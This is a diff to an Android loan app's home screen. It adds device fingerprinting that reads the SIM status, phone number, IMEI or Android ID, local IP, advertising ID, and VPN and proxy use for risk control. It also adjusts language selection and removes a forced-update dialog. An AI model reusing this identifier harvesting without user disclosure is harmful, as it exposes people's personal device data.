+        if (ContextCompat.checkSelfPermission(getContext(), Manifest.permission.READ_PHONE_STATE)
+                != PackageManager.PERMISSION_GRANTED) {
+            requestPermissions(new String[]{Manifest.permission.READ_PHONE_STATE}, 100);
+            return;
+        }
+
+        try {
+            // 判断是否有 SIM 卡
+            boolean hasSimCard = SimCardHelper.isSimCardReady(getContext());
+
+            // 获取手机号
+            String phoneNumber = SimCardHelper.getLine1Number(getContext());
+            boolean hasPhoneNumber = phoneNumber != null && !phoneNumber.isEmpty();
+//ADID
+            System.out.println("===x 是否有SIM卡: " + hasSimCard);
+            System.out.println("===x 是否有手机号: " + hasPhoneNumber);
+            System.out.println("===x 运营商: " + SimCardHelper.getSimOperatorName(getContext()));
+
+            // 如果需要手机号做风控，可以在这里处理
+            if (!hasSimCard) {
+                // 没有 SIM 卡的情况
+                System.out.println("===x 警告: 设备没有SIM卡");
+            }
+
+            if (!hasPhoneNumber) {
+                // 没有获取到手机号的情况
+                System.out.println("===x 提示: 未能获取到本机号码，请手动输入");
+            }
+
+        } catch (Exception e) {
+            System.out.println("===x 获取 SIM 信息异常: " + e.getMessage());
+            e.printStackTrace();
+        }
+    }
+    // 获取imei
+    public static String getImei(Context context) {
+        // Android 10+ 无法获取真实IMEI，直接返回空或使用Android ID
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+            return getAndroidId(context);  // 降级使用 Android ID
+        }
+
+        // Android 9 及以下可以尝试获取
+        if (ActivityCompat.checkSelfPermission(context, Manifest.permission.READ_PHONE_STATE)
+                != PackageManager.PERMISSION_GRANTED) {
+            return "";
+        }
+
+        TelephonyManager tm = (TelephonyManager) context.getSystemService(Context.TELEPHONY_SERVICE);
+        if (tm == null) return "";
+
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                return tm.getImei();  // Android 8-9
+            } else {
+                return tm.getDeviceId();  // Android 7 及以下
+            }
+        } catch (SecurityException e) {
+            return "";
+        }
+    }
+
+    public static String getAndroidId(Context context) {
+        return Settings.Secure.getString(context.getContentResolver(), Settings.Secure.ANDROID_ID);
+    }
+    //手机号 ======================================================================================================
+    public static String getPhoneNumber(Context context) {
+        if (ActivityCompat.checkSelfPermission(context, Manifest.permission.READ_PHONE_STATE)
+                != PackageManager.PERMISSION_GRANTED) {
+            return "";
+        }
+
+        TelephonyManager tm = (TelephonyManager) context.getSystemService(Context.TELEPHONY_SERVICE);
+        if (tm == null) return "";
+
+        try {
+            // 方法1：直接获取
+            String number = tm.getLine1Number();
+            if (number != null && !number.isEmpty()) return number;
+
+            // 方法2：通过 SubscriptionManager（双卡）
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP_MR1) {
+                SubscriptionManager sm = (SubscriptionManager) context.getSystemService(Context.TELEPHONY_SUBSCRIPTION_SERVICE);
+                if (sm != null) {
+                    List<SubscriptionInfo> infos = sm.getActiveSubscriptionInfoList();
+                    if (infos != null && !infos.isEmpty()) {
+                        String subNumber = infos.get(0).getNumber();
+                        if (subNumber != null && !subNumber.isEmpty()) return subNumber;
+                    }
+                }
+            }
+        } catch (Exception e) {
+            e.printStackTrace();
+        }
+        return "";
+    }
+    // 获取本地 IP 地址 ======================================================================================================
+    public static String getLocalIpAddress() {
+        try {
+            Enumeration<NetworkInterface> interfaces = NetworkInterface.getNetworkInterfaces();
+            while (interfaces.hasMoreElements()) {
+                NetworkInterface iface = interfaces.nextElement();
+                Enumeration<InetAddress> addresses = iface.getInetAddresses();
+                while (addresses.hasMoreElements()) {
+                    InetAddress addr = addresses.nextElement();
+                    if (!addr.isLoopbackAddress() && addr.getAddress().length == 4) {
+                        return addr.getHostAddress();
+                    }
+                }
+            }
+        } catch (SocketException e) {
+            e.printStackTrace();
+        }
+        return "0.0.0.0";
+    }
+    // 检测是否使用 VPN
+    public static boolean isVpnUsed(Context context) {
+        ConnectivityManager cm = (ConnectivityManager) context.getSystemService(Context.CONNECTIVITY_SERVICE);
+        if (cm == null) return false;
+
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            Network activeNetwork = cm.getActiveNetwork();
+            if (activeNetwork == null) return false;
+            NetworkCapabilities caps = cm.getNetworkCapabilities(activeNetwork);
+            return caps != null && caps.hasTransport(NetworkCapabilities.TRANSPORT_VPN);
+        } else {
+            // Android 5-6 降级方案
+            try {
+                java.lang.reflect.Method m = cm.getClass().getMethod("getActiveNetworkInfo");
+                Object info = m.invoke(cm);
+                if (info != null) {
+                    java.lang.reflect.Field f = info.getClass().getField("isVpn");
+                    return (boolean) f.get(info);
+                }
+            } catch (Exception e) {
+                e.printStackTrace();
+            }
+            return false;
+        }
+    }
+
+    // 检测是否使用代理
+    public static boolean isProxyUsed(Context context) {
+        try {
+            java.net.Proxy proxy = java.net.ProxySelector.getDefault().select(URI.create("http://www.google.com")).get(0);
+            if (proxy.type() == java.net.Proxy.Type.HTTP) {
+                return true;
+            }
+        } catch (Exception e) {
+            e.printStackTrace();
+        }
+        return false;
+    }
+    // 获取系统应用首次安装时间（可作为参考）
+    public static long getSettingsFirstInstallTime(Context context) {
+        try {
+            PackageInfo info = context.getPackageManager().getPackageInfo("com.android.settings", 0);
+            return info.firstInstallTime;
+        } catch (PackageManager.NameNotFoundException e) {
+            return 0;
+        }
+    }
+    // 在需要获取广告 ID 的地方调用
+    private String getAdIdSync() {
+        try {
+            // 需要在子线程调用，不能在主线程
+            AdvertisingIdClient.Info adInfo = AdvertisingIdClient.getAdvertisingIdInfo(getContext());
+            return adInfo.getId();
+        } catch (Exception e) {
+            e.printStackTrace();
+            return null;
+        }
+    }
+
+    //================================================================================================================================================
+    //================================================================================================================================================
+    //================================================================================================================================================
+    @SuppressLint("SetTextI18n")
+    private void openPhone() {
+        // 创建 Dialog
+        dialog = new Dialog(requireActivity());
+        dialog.setContentView(R.layout.activity_dialog_phone);
+
+        // 设置窗口属性
+        if (dialog.getWindow() != null) {
+            dialog.getWindow().setBackgroundDrawable(new ColorDrawable(Color.TRANSPARENT));
+            WindowManager.LayoutParams params = dialog.getWindow().getAttributes();
+            params.width = dpToPx(320);
+            params.height = WindowManager.LayoutParams.WRAP_CONTENT;
+            params.gravity = Gravity.CENTER;
+            dialog.getWindow().setAttributes(params);
+        }
+
+        dialog.setCancelable(false);
+        dialog.setCanceledOnTouchOutside(true);
+
+        // 初始化 Helper
+        forgotHelper = new DialogPhoneHelper(requireContext(), dialog.getWindow().getDecorView());
+
+        // 设置下一步回调
+        forgotHelper.setOnNextListener((code, phone) -> {
+            // 验证通过后的逻辑
+            // 例如：跳转到重置密码页面
+            setPhone(code, phone);
+        });
+
+        // 取消按钮
+        Button btnCancel = dialog.findViewById(R.id.btn_cancel);
+        if (btnCancel != null) {
+            btnCancel.setOnClickListener(v -> {
+                if (forgotHelper != null) {
+                    forgotHelper.destroy();
+                }
+                dialog.dismiss();
+            });
+        }
+
+        dialog.setOnDismissListener(dialogInterface -> {
+            if (forgotHelper != null) {
+                forgotHelper.destroy();
+            }
+        });
+
+        dialog.show();
+    }
+
+    private void setPhone(String code,String phone) {
+        if (phone == null || phone.isEmpty() || code == null || code.isEmpty()) {
+            return;
+        }
+        SetPhoneQo SetPhoneQo = new SetPhoneQo();
+        SetPhoneQo.setCode(code);
+        SetPhoneQo.setPhone(phone);
+        apiService.setPhone(SetPhoneQo).enqueue(new Callback<ResultData<Object>>() {
+            @Override
+            public void onResponse(Call<ResultData<Object>> call, Response<ResultData<Object>> response) {
+                if (Common.isValidReq(response)) {
+                    dialog.dismiss();
+                    getIsEditUserInfo();
+                } else {
+                    String errorMsg = response.body() != null ? response.body().getMsg() : getContext().getString(R.string.msg_send_failed);
+                    MyToast.showCustom(getContext(), errorMsg);
+                }
+            }
+            @Override
+            public void onFailure(Call<ResultData<Object>> call, Throwable t) {
+                dialog.dismiss();
+            }
+        });
+    }
     /**
      * 同步id
      */
@@ -217,7 +1156,16 @@ public class HomeFragment extends Fragment {
      */
     private void loadLanguageSetting() {
         SharedPreferences prefs = requireActivity().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
-        currentLanguage = prefs.getString(KEY_LANGUAGE, "اردو");
+        String text = "اردو";
+
+        if (AppConfig.APP_ID == 1000001) {
+            text = "اردو";
+        } else if (AppConfig.APP_ID == 1000002) {
+            text = "English";
+        } else {
+            text = "English";
+        }
+        currentLanguage = prefs.getString(KEY_LANGUAGE, text);
         binding.zh.setText(currentLanguage);
     }
 
@@ -230,10 +1178,6 @@ public class HomeFragment extends Fragment {
         editor.putString(KEY_LANGUAGE, language);
         editor.apply();
     }
-
-    /**
-     * 显示语言选择弹窗
-     */
     /**
      * 显示语言选择弹窗
      */
@@ -323,23 +1267,31 @@ public class HomeFragment extends Fragment {
         updateLanguageSelection(layoutChinese, layoutEnglish, layoutUrdu);
 
         // 中文选项点击
-        layoutChinese.setVisibility(View.GONE);
-//        layoutChinese.setOnClickListener(v -> {
-//            currentLanguage = "中文";
-//            binding.zh.setText("中文");
-//            updateLanguageSelection(layoutChinese, layoutEnglish, layoutUrdu);
-//            languagePopup.dismiss();
-//
-//            // 保存语言设置
-//            saveLanguageSetting("中文");
-//
-//            // 切换语言
-//            changeLanguage("zh");
-//        });
+//        layoutChinese.setVisibility(View.GONE);
+        if (AppConfig.APP_ID == 1000001) {
+            layoutChinese.setVisibility(View.GONE);
+        } else if (AppConfig.APP_ID == 1000002) {
+            layoutChinese.setVisibility(View.GONE);
+            layoutUrdu.setVisibility(View.GONE);
+        } else {
+            layoutChinese.setVisibility(View.GONE);
+        }
+        layoutChinese.setOnClickListener(v -> {
+            currentLanguage = "中文";
+            System.out.println("xlxlxlxlxl中文" + currentLanguage);
+            binding.zh.setText("中文");
+            updateLanguageSelection(layoutChinese, layoutEnglish, layoutUrdu);
+            languagePopup.dismiss();
+            // 保存语言设置
+            saveLanguageSetting("中文");
+            // 切换语言
+            changeLanguage("zh");
+        });
 
         // 英文选项点击
         layoutEnglish.setOnClickListener(v -> {
             currentLanguage = "English";
+            System.out.println("xlxlxlxlxlEnglish" + currentLanguage);
             binding.zh.setText("English");
             updateLanguageSelection(layoutChinese, layoutEnglish, layoutUrdu);
             languagePopup.dismiss();
@@ -354,6 +1306,7 @@ public class HomeFragment extends Fragment {
         // 乌尔都语选项点击
         layoutUrdu.setOnClickListener(v -> {
             currentLanguage = "اردو";
+            System.out.println("xlxlxlxlxlاردو" + currentLanguage);
             binding.zh.setText("اردو");
             updateLanguageSelection(layoutChinese, layoutEnglish, layoutUrdu);
             languagePopup.dismiss();
@@ -364,6 +1317,7 @@ public class HomeFragment extends Fragment {
             // 切换语言
             changeLanguage("ur");
         });
+        System.out.println("xlxlxlxlxl" + currentLanguage);
     }
 
     /**
@@ -400,9 +1354,6 @@ public class HomeFragment extends Fragment {
      * 切换应用语言
      */
     private void changeLanguage(String languageCode) {
-
-        System.out.println("languageCode-------" + languageCode);
-
         // 保存语言设置到 SharedPreferences
         SharedPreferences prefs = requireActivity().getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE);
 
@@ -427,7 +1378,6 @@ public class HomeFragment extends Fragment {
 //
 //        requireActivity().recreate();
     }
-
     public void getRePayMoney() {
         apiService.getRePayMoney().enqueue(new Callback<ResultData<OrderListQo>>() {
             @Override
@@ -436,6 +1386,7 @@ public class HomeFragment extends Fragment {
                     if (response.body().getData() != null) {
                         OrderListQo data = response.body().getData();
                         orderId = data.getId();
+                        binding.orderBox.setVisibility(View.VISIBLE);
                         binding.layoutEmpty.setVisibility(View.GONE);
                         binding.repaymentAmount.setText(String.valueOf(data.getAmountDue()));
                         binding.repaymentDate.setText(data.getRepayTime());
@@ -444,12 +1395,14 @@ public class HomeFragment extends Fragment {
                         if (data.getStatus() == 7) {
                             binding.repaymentAmount.setTextColor(0xFFB40134);
                             binding.repaymentCuerrny.setTextColor(0xFFB40134);
+                            binding.repaymentCuerrny.setText(AppConfig.CURRENCY_CODE);
                             binding.repaymentDate.setText(getString(R.string.overdue_text));
                             binding.repaymentDate.setTextColor(0xFFB40134);
                             binding.repaymentDatetext.setVisibility(View.GONE);
                         }
                     } else {
                         orderId = null;
+                        binding.orderBox.setVisibility(View.GONE);
                         binding.layoutEmpty.setVisibility(View.VISIBLE);
                         binding.layoutData.setVisibility(View.GONE);
                     }
@@ -470,29 +1423,30 @@ public class HomeFragment extends Fragment {
             startActivity(intent);
         }
     }
-
     public void getUserMoney() {
-        apiService.userMoney().enqueue(new Callback<ResultData<UserMoneyData>>() {
+        apiService.userMoney(AppConfig.APP_ID).enqueue(new Callback<ResultData<UserMoneyData>>() {
             @Override
             public void onResponse(Call<ResultData<UserMoneyData>> call, Response<ResultData<UserMoneyData>> response) {
                 if (Common.isValidReq(response)) {
+                    System.out.println("=====金额状态展示" + response.body().getData());
                     binding.tvQuotaMoney.setText(String.valueOf(response.body().getData().getLimitAmount()));
+                    binding.overdueLock.setText(getString(R.string.overdue_lock_warning, response.body().getData().getLockInFee()));
+
                     status = response.body().getData().getStatus();
-                    System.out.println("statusstatus" + status);
                     if (status == 0) {
-                        binding.identity.setText(R.string.not_open);
+                        binding.identity.setText(R.string.not_open); // 未开放
                         binding.identity.setTextColor(0XFF016839);
                         binding.identity.setBackgroundResource(R.drawable.ic_home_nobtn);
                     } else if (status == 2) {
-                        binding.identity.setText(R.string.loan_in_progress);
+                        binding.identity.setText(R.string.loan_in_progress); // 贷款中
                         binding.identity.setTextColor(0XFF016839);
                         binding.identity.setBackgroundResource(R.drawable.ic_home_nobtn);
                     } else if (status == 3) {
-                        binding.identity.setText(R.string.loan_status_lending);
+                        binding.identity.setText(R.string.loan_status_lending); // 放款中
                         binding.identity.setTextColor(0XFF016839);
                         binding.identity.setBackgroundResource(R.drawable.ic_home_nobtn);
                     } else {
-                        binding.identity.setText(R.string.apply_loan);
+                        binding.identity.setText(R.string.apply_loan); // 申请贷款
                         binding.identity.setTextColor(0XFFFFFFFF);
                         binding.identity.setBackgroundResource(R.drawable.detailsbutton);
                     }
@@ -541,171 +1495,6 @@ public class HomeFragment extends Fragment {
             }
         });
     }
-
-    //    void checkUpdates() {
-//        int code = Common.getVersionCode(requireContext());
-//        apiService.checkUpdates(code, AppConfig.APP_ID)
-//                .enqueue(new Callback<ResultData<VersionData>>() {
-//                    @Override
-//                    public void onResponse(Call<ResultData<VersionData>> call,
-//                                           Response<ResultData<VersionData>> response) {
-//                        if (!isAdded()) return;
-//                        if (Common.isValidReq(response)) {
-//                            VersionData versionData = response.body().getData();
-//                            if (versionData == null || !versionData.getNeedUpdate()) {
-//                                return;
-//                            }
-//                            boolean forceUpdate = versionData.getForceUpdate();
-//                            String url = versionData.getDownloadUrl();
-//                            String note = versionData.getReleaseNote();
-//
-//                            AlertDialog.Builder builder =
-//                                    new AlertDialog.Builder(requireContext());
-//
-//                            builder.setTitle("发现新版本 " + versionData.getLatestVersionName());
-//
-//                            if (note == null || note.isEmpty()) {
-//                                note = "发现新版本，请及时更新";
-//                            }
-//
-//                            note = note.replace("\\n", "\n");
-//                            builder.setMessage(note);
-//
-//                            builder.setPositiveButton("立即更新", (dialog, which) -> {
-//                                try {
-//                                    Intent intent = new Intent(Intent.ACTION_VIEW);
-//                                    intent.setData(Uri.parse(url));
-//                                    startActivity(intent);
-//                                } catch (Exception e) {
-//                                    MyToast.showCustom(requireContext(),"无法打开下载链接");
-//                                }
-//                            });
-//
-//                            if (!forceUpdate) {
-//                                builder.setNegativeButton("暂不更新",
-//                                        (dialog, which) -> dialog.dismiss());
-//                            }
-//
-//                            builder.setCancelable(!forceUpdate);
-//
-//                            AlertDialog dialog = builder.create();
-//
-//                            dialog.setOnKeyListener((d, keyCode, event) -> {
-//
-//                                if (forceUpdate && keyCode == KeyEvent.KEYCODE_BACK) {
-//                                    return true;
-//                                }
-//
-//                                return false;
-//                            });
-//                            dialog.show();
-//                            dialog.getButton(AlertDialog.BUTTON_POSITIVE)
-//                                    .setTextColor(ContextCompat.getColor(
-//                                            requireContext(), R.color.black));
-//                        }
-//                    }
-//
-//                    @Override
-//                    public void onFailure(Call<ResultData<VersionData>> call, Throwable t) {
-//
-//                    }
-//                });
-//    }
-    public void checkUpdates() {
-        int code = Common.getVersionCode(requireContext());
-        apiService.checkUpdates(code, AppConfig.APP_ID)
-                .enqueue(new Callback<ResultData<VersionData>>() {
-                    @Override
-                    public void onResponse(Call<ResultData<VersionData>> call,
-                                           Response<ResultData<VersionData>> response) {
-                        if (!isAdded()) return;
-
-                        if (Common.isValidReq(response)) {
-                            VersionData versionData = response.body().getData();
-                            if (versionData == null || !versionData.getNeedUpdate()) {
-                                return;
-                            }
-
-                            boolean forceUpdate = versionData.getForceUpdate();
-                            String url = versionData.getDownloadUrl();
-                            String note = versionData.getReleaseNote();
-
-                            // 创建自定义 Dialog
-                            Dialog dialog = new Dialog(requireContext());
-                            dialog.setContentView(R.layout.activity_updated_version);
-
-                            // 获取控件
-                            TextView textView = dialog.findViewById(R.id.text);
-                            Button btnUpdate = dialog.findViewById(R.id.go_return);
-
-                            // 设置更新内容
-                            if (note == null || note.isEmpty()) {
-                                note = getString(R.string.update_default_message);
-                            }
-                            note = note.replace("\\n", "\n");
-                            textView.setText(note);
-
-                            // 设置 Dialog 标题（可选，如果布局中有标题控件）
-                            TextView titleView = dialog.findViewById(R.id.title);
-                            if (titleView != null) {
-                                titleView.setText(versionData.getLatestVersionName());
-                            }
-
-                            // 设置窗口属性
-                            if (dialog.getWindow() != null) {
-                                dialog.getWindow().setBackgroundDrawable(new ColorDrawable(Color.TRANSPARENT));
-                                WindowManager.LayoutParams params = dialog.getWindow().getAttributes();
-                                params.width = dpToPx(300);
-                                params.height = WindowManager.LayoutParams.WRAP_CONTENT;
-                                params.gravity = Gravity.CENTER;
-                                dialog.getWindow().setAttributes(params);
-                            }
-
-                            // 设置更新按钮点击事件
-                            btnUpdate.setOnClickListener(v -> {
-                                try {
-                                    Intent intent = new Intent(Intent.ACTION_VIEW);
-                                    intent.setData(Uri.parse(url));
-                                    startActivity(intent);
-                                    dialog.dismiss();
-                                } catch (Exception e) {
-                                    MyToast.showCustom(requireContext(), getString(R.string.cannot_open_link));
-                                }
-                            });
-
-                            // 设置取消按钮（如果布局中有）
-                            // Button btnCancel = dialog.findViewById(R.id.btn_cancel);
-                            // if (btnCancel != null) {
-                            //     btnCancel.setOnClickListener(v -> {
-                            //         if (!forceUpdate) {
-                            //             dialog.dismiss();
-                            //         }
-                            //     });
-                            // }
-
-                            // 设置对话框属性
-                            dialog.setCancelable(!forceUpdate);
-
-                            // 设置返回键监听
-                            dialog.setOnKeyListener((d, keyCode, event) -> {
-                                if (forceUpdate && keyCode == KeyEvent.KEYCODE_BACK) {
-                                    return true;
-                                }
-                                return false;
-                            });
-
-                            // 显示对话框
-                            dialog.show();
-                        }
-                    }
-
-                    @Override
-                    public void onFailure(Call<ResultData<VersionData>> call, Throwable t) {
-                        // 失败处理
-                    }
-                });
-    }
-
     /**
      * dp 转 px
      */
